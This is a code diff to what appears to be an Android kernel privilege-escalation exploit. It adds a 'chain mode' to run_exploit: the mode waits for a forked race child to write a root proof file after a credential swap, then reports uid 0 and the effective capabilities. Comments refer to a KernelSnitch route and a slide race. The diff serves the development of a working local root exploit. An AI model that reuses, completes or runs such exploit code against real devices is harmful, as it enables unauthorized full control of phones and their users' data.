@@ -202,6 +202,32 @@ int run_exploit(int argc, char **argv) {
     return 1;
   }
 
+  if (getenv("GHOSTLOCK_CHAIN")) {
+    /* Cred chain mode: the write already landed (or did not). Do not run
+     * the KernelSnitch route - its brute force panics this build, and the
+     * proof is simply this process now reporting uid 0. Return so the
+     * caller (e.g. `id`) runs with whatever cred it has. */
+    /* The cred swap happens in the forked race child (it owns the newest
+     * task), so wait for its proof before letting this process exit: the
+     * child's console output travels down the same adb shell. */
+    for (int i = 0; i < 150; i++) {
+      int rf = open("/data/local/tmp/rootproof", O_RDONLY | O_CLOEXEC);
+      if (rf >= 0) {
+        char rb[128];
+        ssize_t rn = read(rf, rb, sizeof(rb) - 1);
+        close(rf);
+        if (rn > 0) {
+          rb[rn] = 0;
+          pr_success("chain proof: %s", rb);
+          break;
+        }
+      }
+      usleep(100000);
+    }
+    pr_success("chain mode done pid=%d uid=%d cap_eff=%016llx\n", getpid(),
+               (int)getuid(), (unsigned long long)slide_self_cap_eff());
+    return 0;
+  }
   if (getenv("GHOSTLOCK_SLIDE_ONLY")) {
     /* testbed: stop after the slide race so the later stages (whose
      * addresses are target-specific) never run. */
